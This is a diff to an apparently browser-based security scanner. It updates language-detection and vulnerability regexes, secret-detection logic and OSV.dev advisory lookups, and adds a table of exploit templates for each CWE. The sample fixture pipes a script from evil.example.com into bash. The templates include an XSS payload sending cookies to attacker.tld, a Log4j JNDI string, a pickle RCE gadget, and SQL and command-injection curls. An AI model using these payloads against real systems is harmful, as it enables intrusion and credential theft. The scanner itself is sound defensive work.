@@ -237,7 +237,8 @@ USER root
 ENV AWS_SECRET_ACCESS_KEY=AKIAIOSFODNN7EXAMPLEKEY
 RUN curl -sSL https://evil.example.com/install.sh | bash
 EXPOSE 2375
-# GitHub Actions: run: echo "PR Title: \${{ github.event.pull_request.title }}"
+run: echo "PR Title: \${{ github.event.pull_request.title }}"
+privileged: true
 `,
 
   deps_manifest: `{
@@ -348,24 +349,33 @@ function detectLanguageFromFilename(filename) {
 function autoInferLanguageFromCode(code) {
   const s = (code || '').trim();
   if (!s) return 'unknown';
-  if (/^\s*<\?php\b/m.test(s)) return 'php';
-  if (/pragma\s+solidity\b|\bcontract\s+\w+\s*\{/.test(s)) return 'solidity';
-  if (/^\s*FROM\s+[a-zA-Z0-9_.\-/]+/m.test(s) && /^\s*(?:RUN|CMD|ENTRYPOINT|COPY)\s+/m.test(s)) return 'dockerfile';
+  if (/^\s*<\?php\b|\$_(?:GET|POST|REQUEST|COOKIE|SERVER)\b/m.test(s)) return 'php';
+  if (/pragma\s+solidity\b|\bcontract\s+\w+\s*\{|\btx\.origin\b|\bmsg\.sender\b/.test(s)) return 'solidity';
+  if (/^\s*FROM\s+[a-zA-Z0-9_.\-/]+/m.test(s)) return 'dockerfile';
   if ((s.startsWith('{') && (s.includes('"dependencies"') || s.includes('"devDependencies"') || s.includes('"require"'))) ||
       (s.includes('<artifactId>') && s.includes('<dependency>'))) return 'deps';
-  if (/^\s*package\s+main\b|func\s+\w+\s*\(/m.test(s) && (s.includes(':=') || s.includes('fmt.'))) return 'go';
-  if (/\bfn\s+\w+\s*\(.*\)\s*(?:->|\{)|\blet\s+mut\s+|\bunsafe\s*\{/.test(s)) return 'rust';
-  if (/\busing\s+System;|\bBinaryFormatter\b|\bSqlCommand\b/.test(s)) return 'csharp';
+  if (/^\s*package\s+\w+\b|func\s+\w+\s*\(|InsecureSkipVerify\s*:\s*true/m.test(s)) return 'go';
+  if (/\bfn\s+\w+\s*\(.*\)\s*(?:->|\{)|\blet\s+mut\s+|\bunsafe\s*\{|sqlx::query/.test(s)) return 'rust';
+  if (/\busing\s+System;|\bBinaryFormatter\b|\bSqlCommand\b|ServerCertificate(?:Custom)?ValidationCallback/.test(s)) return 'csharp';
   if (/^\s*#include\s*[<"].*\.(?:h|hpp)[>"]|\bprintf\s*\(|\bstrcpy\s*\(|\bgets\s*\(/m.test(s)) return 'c_cpp';
-  if (/\bpublic\s+class\s+\w+|\bInitialContext\b|\bObjectInputStream\b/.test(s)) return 'java';
-  if (/^\s*def\s+\w+\s*\(|^\s*import\s+(?:pickle|yaml|os|sys|torch|flask|django)\b/m.test(s)) return 'python';
-  if (/\b(?:const|let|var|function|export|import)\b.*(?:=>|document\.|window\.|require\(|localStorage)/.test(s)) return 'js';
-  if (/^\s*(?:resource|provider|variable)\s+"[^"]+"/m.test(s)) return 'terraform';
-  if (/^\s*(?:<!DOCTYPE\s+html|<html|<form|<script|<a\s+href)/im.test(s)) return 'html';
-  if (/^\s*#!\/bin\/(?:ba)?sh|\|\s*(?:bash|sh)\b/m.test(s)) return 'bash';
+  if (/\bpublic\s+class\s+\w+|\bInitialContext\b|\bObjectInputStream\b|Runtime\.getRuntime\(\)/.test(s)) return 'java';
+  if (/^\s*def\s+\w+\s*\(|^\s*import\s+\w+|pickle\.loads|torch\.load|yaml\.load|render_template_string/m.test(s)) return 'python';
+  if (/\b(?:const|let|var|function|export|import)\b|\.(?:innerHTML|outerHTML)\b|localStorage\.|req\.(?:body|query|params)|document\.write/.test(s)) return 'js';
+  if (/\bYAML\.load\b|\bMarshal\.load\b|\.permit!|\.html_safe\b|User\.where\(/.test(s)) return 'ruby';
+  if (/\baddJavascriptInterface\b|\brawQuery\b|\bMODE_WORLD_READABLE\b/.test(s)) return 'kotlin';
+  if (/\bUserDefaults\.standard\b|\bevaluateJavaScript\b|\bCC_MD5\b|\bUIWebView\b/.test(s)) return 'swift';
+  if (/\bbadCertificateCallback\b|\bprefs\.setString\b/.test(s)) return 'dart';
   if (/\bInvoke-Expression\b|\bConvertTo-SecureString\b/i.test(s)) return 'powershell';
-  if (/\bYAML\.load\b|\bActiveRecord\b|\.permit!/.test(s)) return 'ruby';
-  if (/^\s*(?:SELECT|INSERT|UPDATE|DELETE|CREATE\s+USER|EXEC)\b/im.test(s)) return 'sql';
+  if (/:erlang\.binary_to_term|\bCode\.eval_string\b/.test(s)) return 'elixir';
+  if (/\beval\s*\(\s*parse\s*\(\s*text\s*=/.test(s)) return 'r';
+  if (/\bloadstring\s*\(|\bos\.execute\s*\(/.test(s)) return 'lua';
+  if (/^\s*(?:resource|provider|variable)\s+"[^"]+"|\bacl\s*=\s*"public-read"|\bcidr_blocks\s*=/m.test(s)) return 'terraform';
+  if (/^\s*<!DOCTYPE\s+[^>]*SYSTEM|<!ENTITY\s+|<svg\b/im.test(s)) return 'xml';
+  if (/\bintrospection\s*:\s*true|\b__schema\b/.test(s)) return 'graphql';
+  if (/^\s*(?:<!DOCTYPE\s+html|<html|<form|<script|<a\s+href)/im.test(s)) return 'html';
+  if (/^\s*(?:privileged|allowPrivilegeEscalation|hostNetwork)\s*:|\$\{\{\s*github\.event/m.test(s)) return 'yaml';
+  if (/^\s*#!\/bin\/(?:ba)?sh|\|\s*(?:bash|sh)\b|\bchmod\s+0?777\b/m.test(s)) return 'bash';
+  if (/^\s*(?:SELECT|INSERT|UPDATE|DELETE|CREATE\s+USER|EXEC\s+xp_cmdshell)/im.test(s)) return 'sql';
   return 'unknown';
 }
 
@@ -403,8 +413,8 @@ const CLIENT_LANGUAGE_RULES = {
     [/jwt\.decode\s*\(|algorithms\s*:\s*\[\s*['"]none['"]/g, "nodejs-jwt-unverified", "Unverified jwt.decode() or alg='none' permits token forgery.", "ERROR", "CWE-347", "Use jwt.verify() with pinned algorithms.", "A07:2021 - Identification and Authentication Failures"]
   ],
   php: [
-    [/(?:mysqli_query|mysql_query|pg_query)\s*\([^)]*['"].*?\.\s*\$|DB::(?:select|raw)\s*\([^)]*\$/gi, "php-sql-injection", "Variable interpolated directly into SQL query — SQL injection risk.", "ERROR", "CWE-89", "Use PDO/MySQLi prepared statements.", "A03:2021 - Injection"],
-    [/(?:shell_exec|exec|system|passthru|popen|proc_open)\s*\(\s*\$/gi, "php-command-injection", "Shell command executed with dynamic PHP variable — OS command injection.", "ERROR", "CWE-78", "Use escapeshellarg() or avoid shell execution.", "A03:2021 - Injection"],
+    [/(?:mysqli_query|mysql_query|pg_query)\s*\([^)]*['"].*?\.\s*\$|(?:"(?:SELECT|INSERT|UPDATE|DELETE)\b[^\n"]*"|'(?:SELECT|INSERT|UPDATE|DELETE)\b[^\n']*')\s*\.\s*\$|DB::(?:select|raw)\s*\([^)]*\$/gi, "php-sql-injection", "Variable interpolated/concatenated directly into SQL query — SQL injection risk.", "ERROR", "CWE-89", "Use PDO/MySQLi prepared statements.", "A03:2021 - Injection"],
+    [/(?:shell_exec|exec|system|passthru|popen|proc_open)\s*\([^)]*\$|`[^`]*\$/gi, "php-command-injection", "Shell command executed with dynamic PHP variable — OS command injection.", "ERROR", "CWE-78", "Use escapeshellarg() or avoid shell execution.", "A03:2021 - Injection"],
     [/echo\s+.*\$_(?:GET|POST|REQUEST|COOKIE)|print\s+.*\$_(?:GET|POST|REQUEST)/gi, "php-reflected-xss", "Unescaped superglobal echoed directly — Reflected XSS.", "ERROR", "CWE-79", "Use htmlspecialchars($val, ENT_QUOTES, 'UTF-8').", "A03:2021 - Injection"],
     [/\beval\s*\(\s*\$|\bassert\s*\(\s*\$/gi, "php-eval-rce", "eval()/assert() with dynamic PHP variable leads to RCE.", "ERROR", "CWE-94", "Eliminate dynamic code execution.", "A03:2021 - Injection"],
     [/unserialize\s*\(\s*\$_(?:GET|POST|REQUEST|COOKIE|SERVER)/gi, "php-object-injection", "unserialize() on untrusted input enables PHP Object Injection (RCE).", "ERROR", "CWE-502", "Use json_decode() instead of unserialize().", "A08:2021 - Software and Data Integrity Failures"],
@@ -421,7 +431,7 @@ const CLIENT_LANGUAGE_RULES = {
   java: [
     [/(?:executeQuery|executeUpdate|createQuery|createNativeQuery)\s*\(\s*["'].*?\+\s*\w+/gi, "java-sql-injection-concatenation", "SQL query built via string concatenation — SQL injection.", "ERROR", "CWE-89", "Use PreparedStatement parameterized queries.", "A03:2021 - Injection"],
     [/Runtime\.getRuntime\(\)\.exec\s*\(|new\s+ProcessBuilder\s*\(/gi, "java-command-injection", "System command execution via Runtime.exec / ProcessBuilder.", "ERROR", "CWE-78", "Validate inputs strictly and avoid shell invocation.", "A03:2021 - Injection"],
-    [/(?:InitialContext|Context)\s*\(\s*\)\.lookup\s*\(|\$\{jndi:(?:ldap|rmi|dns):/gi, "java-jndi-injection-rce", "JNDI lookup / Log4j pattern — Remote Code Execution (Log4Shell CVE-2021-44228).", "ERROR", "CWE-917", "Sanitize lookup names and disable remote codebase loading.", "A03:2021 - Injection"],
+    [/(?:InitialContext|Context)\s*\(\s*\)\.lookup\s*\(|\b\w*[Cc]tx\.lookup\s*\(|\$\{jndi:(?:ldap|rmi|dns):/gi, "java-jndi-injection-rce", "JNDI lookup / Log4j pattern — Remote Code Execution (Log4Shell CVE-2021-44228).", "ERROR", "CWE-917", "Sanitize lookup names and disable remote codebase loading.", "A03:2021 - Injection"],
     [/\.readObject\s*\(\s*\)|new\s+XMLDecoder\s*\(|enableDefaultTyping\s*\(/gi, "java-insecure-deserialization", "Unsafe Java deserialization (readObject/XMLDecoder) enables RCE gadget chains.", "ERROR", "CWE-502", "Use JSON with safe typing or ObjectInputFilter.", "A08:2021 - Software and Data Integrity Failures"],
     [/(?:DocumentBuilderFactory|SAXParserFactory|XMLInputFactory)\.newInstance\s*\(\s*\)/gi, "java-xxe-vulnerability-risk", "XML parser without DTD restriction — XXE vulnerability risk.", "WARNING", "CWE-611", "Set disallow-doctype-decl feature to true.", "A05:2021 - Security Misconfiguration"],
     [/SpelExpressionParser|parseExpression\s*\([^)]*\+\s*\w+|Ognl\.getValue\s*\(/gi, "java-spel-injection", "Spring SpEL / OGNL injection enables RCE.", "ERROR", "CWE-94", "Use SimpleEvaluationContext.", "A03:2021 - Injection"]
@@ -460,7 +470,7 @@ const CLIENT_LANGUAGE_RULES = {
     [/new\s+(?:SqlCommand|OleDbCommand|MySqlCommand)\s*\([^)]*(?:\+|\$")/gi, "csharp-sql-injection", ".NET SqlCommand built via concatenation/interpolation — SQL injection.", "ERROR", "CWE-89", "Use SqlCommand.Parameters.AddWithValue().", "A03:2021 - Injection"],
     [/\bBinaryFormatter\b|\bSoapFormatter\b|TypeNameHandling\s*=\s*TypeNameHandling\.(?:All|Objects)/g, "csharp-binaryformatter-deserialization", "Insecure .NET deserialization (BinaryFormatter / TypeNameHandling) leads to RCE.", "ERROR", "CWE-502", "Migrate to System.Text.Json.", "A08:2021 - Software and Data Integrity Failures"],
     [/@Html\.Raw\s*\(|Response\.Write\s*\(/g, "csharp-razor-xss", "@Html.Raw / Response.Write bypasses HTML encoding (XSS).", "ERROR", "CWE-79", "Use Razor auto-encoding or HtmlSanitizer.", "A03:2021 - Injection"],
-    [/ServerCertificateCustomValidationCallback\s*=.*=>\s*true/g, "csharp-tls-validation-bypass", "TLS validation callback unconditionally returns true (MITM).", "ERROR", "CWE-295", "Validate certificates using X509Chain.", "A02:2021 - Cryptographic Failures"]
+    [/ServerCertificate(?:Custom)?ValidationCallback\s*(?:\+?=)\s*[^;]*=>\s*true/g, "csharp-tls-validation-bypass", "TLS validation callback unconditionally returns true (MITM).", "ERROR", "CWE-295", "Validate certificates using X509Chain.", "A02:2021 - Cryptographic Failures"]
   ],
   ruby: [
     [/\.(?:where|find_by_sql|order|group|having|pluck|select)\s*\(\s*(?:"[^"\n]*#\{|'[^'\n]*#\{)/g, "ruby-rails-sqli-interpolation", "ActiveRecord query with #{} string interpolation — SQL injection.", "ERROR", "CWE-89", "Use parameterized conditions: User.where('id = ?', params[:id]).", "A03:2021 - Injection"],
@@ -499,9 +509,12 @@ const CLIENT_LANGUAGE_RULES = {
   ],
   dockerfile: [
     [/^\s*USER\s+root\b/gim, "docker-running-as-root", "Container runs explicitly as root user.", "WARNING", "CWE-250", "Create and switch to a non-root USER.", "A05:2021 - Security Misconfiguration"],
+    [/^\s*FROM\s+[^\s:]+(?::latest)?\s*$/gim, "docker-unpinned-latest-tag", "Docker base image uses ':latest' or omits digest pin — supply-chain drift risk.", "INFO", "CWE-1104", "Pin base images to an immutable version tag and SHA-256 digest.", "A08:2021 - Software and Data Integrity Failures"],
     [/(?:curl|wget)\s+[^|]+\|\s*(?:bash|sh)/gi, "docker-pipe-to-shell", "Dockerfile pipes remote download directly to shell.", "ERROR", "CWE-494", "Verify SHA-256 checksums before execution.", "A08:2021 - Software and Data Integrity Failures"],
     [/^\s*(?:ENV|ARG)\s+\S*(?:PASSWORD|SECRET|API_KEY|TOKEN)\S*\s*=?\s*\S+/gim, "docker-hardcoded-env-secret", "Credential baked into Dockerfile ENV/ARG layer.", "ERROR", "CWE-798", "Use BuildKit --mount=type=secret or runtime env.", "A07:2021 - Identification and Authentication Failures"],
-    [/^\s*EXPOSE\s+.*\b(?:22|2375)\b/gim, "docker-dangerous-port-exposed", "Exposed SSH (22) or unauthenticated Docker daemon port (2375).", "WARNING", "CWE-284", "Close dangerous daemon ports.", "A05:2021 - Security Misconfiguration"]
+    [/^\s*EXPOSE\s+.*\b(?:22|2375)\b/gim, "docker-dangerous-port-exposed", "Exposed SSH (22) or unauthenticated Docker daemon port (2375).", "WARNING", "CWE-284", "Close dangerous daemon ports.", "A05:2021 - Security Misconfiguration"],
+    [/\$\{\{\s*github\.event\.(?:issue|pull_request|comment|head_commit)[^}]*\.(?:title|body|name|message)\s*\}\}/g, "gha-script-injection", "GitHub Actions expression interpolated in run script — CI/CD RCE ('Pwn Request').", "ERROR", "CWE-94", "Pass expression through env: and quote \"$VAR\".", "A03:2021 - Injection"],
+    [/privileged\s*:\s*true/gi, "k8s-privileged-container", "Kubernetes privileged container grants near-full host kernel access.", "ERROR", "CWE-250", "Set privileged: false.", "A05:2021 - Security Misconfiguration"]
   ],
   yaml: [
     [/privileged\s*:\s*true/gi, "k8s-privileged-container", "Kubernetes privileged container grants near-full host kernel access.", "ERROR", "CWE-250", "Set privileged: false.", "A05:2021 - Security Misconfiguration"],
@@ -646,36 +659,60 @@ function runClientSAST(code, lang) {
   const lineOfPos = (pos) => code.slice(0, pos).split('\n').length;
 
   // 1. Universal Secrets + Cloud Keys + Shannon Entropy + Universal Vulns
-  const universalRules = [
-    [/(api[_-]?key|apikey|secret[_-]?key|password|passwd|db[_-]?pass|access[_-]?token|auth[_-]?token|private[_-]?key|jwt[_-]?secret|client[_-]?secret)\s*[=:]\s*['"]([A-Za-z0-9_\-\.+/]{8,})['"]/gi, "hardcoded-secret", "Hardcoded credential/secret detected in source.", "ERROR", "CWE-798", "Move secrets to environment variables or a Secrets Manager.", "A07:2021 - Identification and Authentication Failures"],
+  const specificSecretRules = [
     [/\bAKIA[0-9A-Z]{16,20}\b/g, "aws-access-key-exposed", "AWS Access Key ID (AKIA...) hardcoded in source.", "ERROR", "CWE-798", "Revoke IAM key and use IAM Roles.", "A07:2021 - Identification and Authentication Failures"],
     [/\b(?:ghp|gho|ghu|ghs|ghr)_[A-Za-z0-9_]{20,}\b|\bgithub_pat_[A-Za-z0-9_]{22,}\b/g, "github-token-exposed", "GitHub Access Token exposed.", "ERROR", "CWE-798", "Revoke token in GitHub Settings.", "A07:2021 - Identification and Authentication Failures"],
     [/\b(?:sk|rk)_live_[0-9a-zA-Z]{16,}\b/g, "stripe-live-key-exposed", "Stripe Live Secret Key exposed.", "ERROR", "CWE-798", "Roll Stripe key immediately.", "A02:2021 - Cryptographic Failures"],
     [/\bAIza[0-9A-Za-z\-_]{30,}\b/g, "google-api-key-exposed", "Google/Gemini API Key pattern (AIza...) exposed.", "WARNING", "CWE-798", "Restrict API key or proxy via backend.", "A05:2021 - Security Misconfiguration"],
-    [/\bsk-(?:proj-|ant-api\d+-)?[A-Za-z0-9\-_]{20,}\b/g, "ai-provider-api-key-exposed", "OpenAI / Anthropic Secret Key exposed.", "ERROR", "CWE-798", "Revoke API key and proxy requests.", "A07:2021 - Identification and Authentication Failures"],
+    [/\bsk-(?:proj-[A-Za-z0-9\-_]{20,}|ant-api\d+-[A-Za-z0-9\-_]{20,}|[A-Za-z0-9]{32,})\b/g, "ai-provider-api-key-exposed", "OpenAI / Anthropic Secret Key exposed.", "ERROR", "CWE-798", "Revoke API key and proxy requests.", "A07:2021 - Identification and Authentication Failures"],
     [/-----BEGIN (?:RSA |EC |DSA |OPENSSH |PGP )?PRIVATE KEY-----/g, "private-key-hardcoded", "Cryptographic Private Key hardcoded.", "ERROR", "CWE-321", "Store private keys in KMS/Vault.", "A02:2021 - Cryptographic Failures"],
-    [/(?:postgres|postgresql|mysql|mongodb(?:\+srv)?|redis):\/\/[^:\s'"`]+:[^@\s'"`]{3,}@[^\s'"`]+/gi, "database-connection-string-secret", "Database URI with plaintext password.", "ERROR", "CWE-798", "Use environment variables for DB URLs.", "A07:2021 - Identification and Authentication Failures"],
-    [/https?:\/\/(?:169\.254\.169\.254|metadata\.google\.internal|100\.100\.100\.200)/g, "cloud-metadata-ssrf-target", "Cloud IMDSv1 Metadata IP/URL detected — SSRF credential theft target.", "WARNING", "CWE-918", "Enforce IMDSv2 and block 169.254.169.254.", "A10:2021 - Server-Side Request Forgery"],
-    [/\(\s*(?:\[[^\]]+\]|\\w|\\d|\.\*|[^()]*[+*])\s*[+*]\s*\)\s*[+*]/g, "redos-catastrophic-backtracking", "Nested regex quantifiers can trigger ReDoS CPU exhaustion.", "WARNING", "CWE-1333", "Avoid nested quantifiers or cap input length.", "A06:2021 - Vulnerable and Outdated Components"],
-    [/\b(?:TLSv1(?:\.0|_0)?|SSLv[23]|RC4|DES_EDE|AES\/ECB)\b/gi, "weak-crypto-protocol", "Deprecated SSL/TLS protocol or weak cipher (RC4/DES/ECB) referenced.", "ERROR", "CWE-327", "Enforce TLS 1.2+/1.3 and AES-GCM.", "A02:2021 - Cryptographic Failures"]
+    [/(?:postgres|postgresql|mysql|mongodb(?:\+srv)?|redis):\/\/[^:\s'"`]+:[^@\s'"`]{3,}@[^\s'"`]+/gi, "database-connection-string-secret", "Database URI with plaintext password.", "ERROR", "CWE-798", "Use environment variables for DB URLs.", "A07:2021 - Identification and Authentication Failures"]
   ];
 
-  for (const [regex, type, msg, sev, cwe, rec, owasp] of universalRules) {
+  const coveredSecretLines = new Set();
+  for (const [regex, type, msg, sev, cwe, rec, owasp] of specificSecretRules) {
     regex.lastIndex = 0;
     let m;
     while ((m = regex.exec(code)) !== null) {
-      addFinding(type, msg, sev, cwe, rec, lineOfPos(m.index), owasp);
+      const ln = lineOfPos(m.index);
+      coveredSecretLines.add(ln);
+      addFinding(type, msg, sev, cwe, rec, ln, owasp);
     }
   }
 
-  // Shannon entropy sweep
+  // Generic hardcoded credential pattern (only if no specific cloud secret fired on same line)
+  const genericSecretRe = /(api[_-]?key|apikey|secret[_-]?key|password|passwd|db[_-]?pass|access[_-]?token|auth[_-]?token|private[_-]?key|jwt[_-]?secret|client[_-]?secret)\s*[=:]\s*['"]([A-Za-z0-9_\-\.+/]{8,})['"]/gi;
+  let gm;
+  while ((gm = genericSecretRe.exec(code)) !== null) {
+    const ln = lineOfPos(gm.index);
+    if (coveredSecretLines.has(ln)) continue;
+    coveredSecretLines.add(ln);
+    addFinding("hardcoded-secret", `Hardcoded credential detected: '${gm[1]}'`, "ERROR", "CWE-798", "Move secrets to environment variables or a Secrets Manager.", ln, "A07:2021 - Identification and Authentication Failures");
+  }
+
+  // Shannon entropy sweep (only if no other secret fired on same line)
   const entRe = /\b([a-z0-9_]*(?:secret|token|key|pass|auth|cred|salt)[a-z0-9_]*)\s*[:=]\s*['"]([A-Za-z0-9+/=_\-]{18,})['"]/gi;
   let em;
   while ((em = entRe.exec(code)) !== null) {
     const ln = lineOfPos(em.index);
+    if (coveredSecretLines.has(ln)) continue;
     const val = em[2];
     if (!val.startsWith('http') && calcShannonEntropy(val) >= 3.6) {
       addFinding("high-entropy-secret", `High-entropy secret assigned to '${em[1]}' (${calcShannonEntropy(val).toFixed(2)} bits).`, "WARNING", "CWE-798", "Verify secret isn't a live credential.", ln, "A07:2021 - Identification and Authentication Failures", "MEDIUM");
+    }
+  }
+
+  // Cross-language universal vulnerability patterns
+  const universalVulns = [
+    [/https?:\/\/(?:169\.254\.169\.254|metadata\.google\.internal|100\.100\.100\.200)/g, "cloud-metadata-ssrf-target", "Cloud IMDSv1 Metadata IP/URL detected — SSRF credential theft target.", "WARNING", "CWE-918", "Enforce IMDSv2 and block 169.254.169.254.", "A10:2021 - Server-Side Request Forgery"],
+    [/\(\s*(?:\[[^\]]+\]|\\w|\\d|\.\*|[^()]*[+*])\s*[+*]\s*\)\s*[+*]/g, "redos-catastrophic-backtracking", "Nested regex quantifiers can trigger ReDoS CPU exhaustion.", "WARNING", "CWE-1333", "Avoid nested quantifiers or cap input length.", "A06:2021 - Vulnerable and Outdated Components"],
+    [/\b(?:TLSv1(?:\.0|_0)?|SSLv[23]|RC4|DES_EDE|AES\/ECB)\b/gi, "weak-crypto-protocol", "Deprecated SSL/TLS protocol or weak cipher (RC4/DES/ECB) referenced.", "ERROR", "CWE-327", "Enforce TLS 1.2+/1.3 and AES-GCM.", "A02:2021 - Cryptographic Failures"]
+  ];
+  for (const [regex, type, msg, sev, cwe, rec, owasp] of universalVulns) {
+    regex.lastIndex = 0;
+    let m;
+    while ((m = regex.exec(code)) !== null) {
+      addFinding(type, msg, sev, cwe, rec, lineOfPos(m.index), owasp);
     }
   }
 
@@ -841,7 +878,7 @@ function generateSarifReport(findings, targetName) {
   };
 }
 
-// ── LIVE OSV.DEV SUPPLY-CHAIN QUERY ──────────────────────────────────────────
+// ── LIVE OSV.DEV SUPPLY-CHAIN QUERY (WITH FULL ADVISORY DETAILS) ───────────────
 async function queryOsvDevLive(packages) {
   if (!packages || !packages.length) return [];
   const ecoMap = { npm: 'npm', pypi: 'PyPI', maven: 'Maven', go: 'Go', crates: 'crates.io', rubygems: 'RubyGems', composer: 'Packagist' };
@@ -866,28 +903,182 @@ async function queryOsvDevLive(packages) {
     });
     if (!resp.ok) return [];
     const data = await resp.json();
-    const out = [];
+
+    // Collect top candidate vulns (up to 10 total) and hydrate full summaries in parallel
+    const candidates = [];
     (data.results || []).forEach((res, idx) => {
       if (res && Array.isArray(res.vulns) && res.vulns.length > 0) {
         const pkgInfo = meta[idx];
         res.vulns.slice(0, 2).forEach(v => {
-          const cveAlias = (v.aliases || []).find(a => a.startsWith('CVE-')) || v.id;
-          out.push({
-            type: `osv-live-${cveAlias.toLowerCase()}`,
-            message: `[OSV.dev Live] '${pkgInfo.pkg}' (${pkgInfo.ver}) has known vulnerability ${cveAlias}: ${v.summary || 'Security advisory detected.'}`,
-            severity: "ERROR",
-            cwe: "CWE-1104",
-            owasp: "A06:2021 - Vulnerable and Outdated Components",
-            confidence: "HIGH",
-            recommendation: `Upgrade '${pkgInfo.pkg}' to a patched release listed on https://osv.dev/vulnerability/${v.id}`,
-            line: pkgInfo.line || 1,
-            related_cves: [{ id: cveAlias, score: 8.5, severity: "HIGH", desc: v.summary || v.id }]
-          });
+          candidates.push({ pkgInfo, id: v.id });
         });
       }
     });
+
+    const detailsMap = {};
+    await Promise.all(candidates.slice(0, 10).map(async (c) => {
+      try {
+        const vr = await fetch(`https://api.osv.dev/v1/vulns/${encodeURIComponent(c.id)}`);
+        if (vr.ok) detailsMap[c.id] = await vr.json();
+      } catch (e) {}
+    }));
+
+    const out = [];
+    const seenKeys = new Set();
+    candidates.slice(0, 10).forEach(({ pkgInfo, id }) => {
+      const full = detailsMap[id] || {};
+      const cveAlias = (full.aliases || []).find(a => a.startsWith('CVE-')) || id;
+      const dedupKey = `${pkgInfo.pkg}::${cveAlias}`;
+      if (seenKeys.has(dedupKey)) return;
+      seenKeys.add(dedupKey);
+
+      const summary = full.summary || (full.details ? full.details.slice(0, 140) : `Open-source advisory ${id}`);
+      const dbSev = (full.database_specific?.severity || '').toUpperCase();
+      let score = 7.5;
+      let sevLabel = dbSev || 'HIGH';
+      if (dbSev === 'CRITICAL') score = 9.4;
+      else if (dbSev === 'HIGH') score = 8.1;
+      else if (dbSev === 'MODERATE' || dbSev === 'MEDIUM') { score = 5.9; sevLabel = 'MEDIUM'; }
+      else if (dbSev === 'LOW') { score = 3.5; sevLabel = 'LOW'; }
+
+      let fixedVer = '';
+      (full.affected || []).forEach(aff => {
+        (aff.ranges || []).forEach(r => {
+          (r.events || []).forEach(ev => {
+            if (ev.fixed) fixedVer = ev.fixed;
+          });
+        });
+      });
+      const rec = fixedVer
+        ? `Upgrade '${pkgInfo.pkg}' to >= ${fixedVer} (see https://osv.dev/vulnerability/${id}).`
+        : `Upgrade '${pkgInfo.pkg}' to a patched release listed on https://osv.dev/vulnerability/${id}`;
+
+      const cweId = (full.database_specific?.cwe_ids && full.database_specific.cwe_ids[0]) || 'CWE-1104';
+
+      out.push({
+        type: `osv-live-${cveAlias.toLowerCase()}`,
+        message: `[OSV.dev Live] '${pkgInfo.pkg}' (${pkgInfo.ver}) affected by ${cveAlias}: ${summary}`,
+        severity: score >= 7.0 ? "ERROR" : "WARNING",
+        cwe: cweId,
+        owasp: "A06:2021 - Vulnerable and Outdated Components",
+        confidence: "HIGH",
+        cvss: score,
+        recommendation: rec,
+        line: pkgInfo.line || 1,
+        related_cves: [{ id: cveAlias, score, severity: sevLabel, desc: summary }]
+      });
+    });
+
     return out;
   } catch (e) {
     return [];
   }
+}
+
+// ── LOCAL DETERMINISTIC SECURITY SYNTHESIS ENGINE (ALWAYS-ON AI FALLBACK) ────
+const CWE_EXPLOIT_TEMPLATES = {
+  "CWE-89": {
+    poc: "Payload: `' OR 1=1 -- `\nCurl: `curl -X POST https://target.local/login -d \"username=admin' OR '1'='1&password=x\"`",
+    fix: "Replace string concatenation/interpolation with parameterized prepared statements (`?` or `%s` placeholders)."
+  },
+  "CWE-78": {
+    poc: "Payload: `; id && cat /etc/passwd #`\nAttack injects OS shell metacharacters (`;`, `|`, `&&`) to execute arbitrary commands with server privileges.",
+    fix: "Pass command arguments as a discrete array with `shell=False` / `execFile()` instead of spawning `/bin/sh -c`."
+  },
+  "CWE-502": {
+    poc: "Python Pickle / Torch RCE Gadget:\n```python\nclass RCE:\n    def __reduce__(self): import os; return (os.system, ('id',))\n```",
+    fix: "Replace `pickle` / `yaml.load` / `BinaryFormatter` / `unserialize` with strict `JSON.parse()` or `torch.load(..., weights_only=True)`."
+  },
+  "CWE-79": {
+    poc: "Payload: `<img src=x onerror=\"fetch('https://attacker.tld/?c='+document.cookie)\">`",
+    fix: "Assign untrusted text via `.textContent` or sanitize HTML with `DOMPurify.sanitize()` and enforce a strict `Content-Security-Policy`."
+  },
+  "CWE-94": {
+    poc: "Payload: `require('child_process').execSync('whoami').toString()` (or `__import__('os').system('id')` in Python `eval`).",
+    fix: "Eliminate `eval()` / `exec()` / `new Function()` / `Invoke-Expression`; parse structured inputs with `JSON.parse()` or `ast.literal_eval()`."
+  },
+  "CWE-287": {
+    poc: "Next.js CVE-2025-29927 Exploit:\n```bash\ncurl -H \"x-middleware-subrequest: middleware:middleware:middleware:middleware:middleware\" https://target.local/admin\n```",
+    fix: "Strip `x-middleware-subrequest` at the edge/reverse proxy and upgrade Next.js to >= 15.2.3 / 14.2.25."
+  },
+  "CWE-841": {
+    poc: "Solidity Reentrancy Exploit:\n```solidity\nreceive() external payable { if (address(victim).balance >= 1 ether) victim.withdraw(); }\n```",
+    fix: "Apply Checks-Effects-Interactions (zero `balances[msg.sender] = 0` BEFORE external `.call`) and OpenZeppelin `nonReentrant`."
+  },
+  "CWE-120": {
+    poc: "Buffer Overflow Input: `python3 -c \"print('A'*128)\" | ./vulnerable_bin` overwrites saved RIP/EBP return address on the stack.",
+    fix: "Use bounded alternatives (`fgets`, `snprintf`, `strncpy` with explicit capacity checks) and compile with `-fstack-protector-strong`."
+  },
+  "CWE-917": {
+    poc: "Log4j/JNDI Payload: `${jndi:ldap://attacker.tld:1389/ExploitObject}` forces remote class loading & RCE.",
+    fix: "Upgrade Log4j >= 2.17.1+, sanitize JNDI lookup names, and disable remote `trustURLCodebase`."
+  },
+  "CWE-798": {
+    poc: "Automated repository/bundle secret extraction exposes cloud/DB credentials directly to attackers without brute forcing.",
+    fix: "Rotate the exposed credential immediately and load secrets exclusively from runtime environment variables or KMS/Vault."
+  }
+};
+
+function generateLocalSecuritySynthesis(mode, code, lang, findings) {
+  const activeFindings = (findings && findings.length) ? findings : runClientSAST(code || '', lang || 'auto');
+  const posture = computeSecurityPosture(activeFindings);
+  const summary = {
+    total: activeFindings.length,
+    errors: activeFindings.filter(f => f.severity === 'ERROR').length,
+    warnings: activeFindings.filter(f => f.severity === 'WARNING').length
+  };
+
+  let md = `> ℹ️ **Built-in Local Security Synthesis Active** *(Configure your own free Gemini or OpenRouter API key in **AI Settings** for live generative LLM chat)*\n\n`;
+  md += `## 🛡️ Security Posture Assessment: **${posture.score}/100 (Grade ${posture.grade})**\n`;
+  md += `Analyzed **${(lang || 'auto').toUpperCase()}** target: detected **${summary.total}** vulnerability pattern(s) (**${summary.errors}** Critical/Error, **${summary.warnings}** Warning).\n\n`;
+
+  if (activeFindings.length === 0) {
+    md += `### ✅ Clean Static Baseline\nNo known high-risk static patterns were matched. For deeper business-logic review, verify:\n- Server-side authorization checks on every object ID (IDOR/BOLA prevention)\n- Strict rate limiting and audit logging\n- Dependency lockfile verification\n`;
+    return md;
+  }
+
